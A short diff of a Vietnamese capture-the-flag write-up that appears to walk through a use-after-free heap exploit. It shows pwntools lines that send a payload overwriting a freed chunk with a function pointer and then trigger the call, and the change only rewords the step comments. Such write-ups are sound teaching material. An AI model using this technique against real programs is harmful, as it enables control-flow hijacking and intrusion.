@@ -103,14 +103,14 @@ Luồng thực thi:
     payload+=p64(exe.sym['human_sound'])[:7]    //nhập 15 BYTES do fgets chèn NULL BYTE ở cuối
     p.sendlineafter(b'Name:',payload)
 
-- Gọi `edit_pet(0)` để ghi đè `human_sound()` lên chunk vừa free
+- Gọi `edit_pet(0)` để ghi đè `human_sound()` lên chunk 0x20 vừa free
   
 <br>
 
     p.sendlineafter(b'>',b'4')
     p.sendlineafter(b'Index:',b'0')
 
-- Gọi `play_sound(0)` gọi hàm `human_sound()`
+- Gọi `play_sound()`
   
 <br>
 
